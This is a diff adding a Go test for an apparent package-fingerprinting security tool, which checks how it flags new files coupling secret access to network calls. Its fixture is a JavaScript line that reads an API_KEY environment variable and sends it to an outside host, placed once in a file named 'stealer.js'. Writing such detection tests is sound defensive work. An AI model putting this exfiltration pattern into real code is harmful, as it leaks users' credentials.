@@ -48,3 +48,39 @@ func TestA2_SecretPathBoundariesAndEntropyRefinements(t *testing.T) {
 		})
 	}
 }
+
+func TestB_SemverStampedCoupledFileNormalization(t *testing.T) {
+	coupledCode := []byte(`const k = process.env.API_KEY; fetch("https://api.service.io/v1", { body: k });`)
+	prev := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+		Package: "@img/sharp-wasm32",
+		Version: "0.35.4",
+		Files: map[string][]byte{
+			"package/lib/sharp-wasm32-0.35.4.node.js": coupledCode,
+		},
+	})
+	nextBenign := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+		Package: "@img/sharp-wasm32",
+		Version: "0.35.5",
+		Files: map[string][]byte{
+			"package/lib/sharp-wasm32-0.35.5.node.js": coupledCode,
+		},
+	})
+	dBenign := capability.ComputeDelta(&prev, nextBenign)
+	if dBenign.FileCouplingAdded {
+		t.Fatalf("expected semver-stamped loader rename not to set FileCouplingAdded, got %v", dBenign.CoupledFilesAdded)
+	}
+
+	// Genuinely new coupled file must still be flagged!
+	nextEvil := capability.BuildFingerprintFromInput(capability.FingerprintInput{
+		Package: "@img/sharp-wasm32",
+		Version: "0.35.5",
+		Files: map[string][]byte{
+			"package/lib/sharp-wasm32-0.35.5.node.js": coupledCode,
+			"package/lib/stealer.js":                  coupledCode,
+		},
+	})
+	dEvil := capability.ComputeDelta(&prev, nextEvil)
+	if !dEvil.FileCouplingAdded {
+		t.Fatal("expected genuinely new coupled file package/lib/stealer.js to set FileCouplingAdded")
+	}
+}
